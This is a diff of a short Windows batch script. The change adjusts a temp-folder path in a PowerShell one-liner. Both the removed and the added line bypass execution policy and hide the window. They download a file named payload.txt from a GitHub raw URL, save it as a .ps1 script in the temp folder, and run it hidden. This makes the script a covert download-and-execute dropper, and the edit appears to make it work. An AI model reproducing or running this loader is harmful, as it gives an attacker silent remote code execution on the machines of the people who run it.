@@ -1,3 +1,3 @@
 @echo off
-powershell -ExecutionPolicy Bypass -WindowStyle Hidden -Command "Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/emadcs1234-coder/my-dll-repo/refs/heads/main/payload.txt' -OutFile '%TEMP%\payload.ps1'; Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -WindowStyle Hidden -File %TEMP%\payload.ps1'"
+powershell -ExecutionPolicy Bypass -WindowStyle Hidden -Command "Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/emadcs1234-coder/my-dll-repo/refs/heads/main/payload.txt' -OutFile '$env:TEMP\payload.ps1'; Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -WindowStyle Hidden -File $env:TEMP\payload.ps1'"
 exit
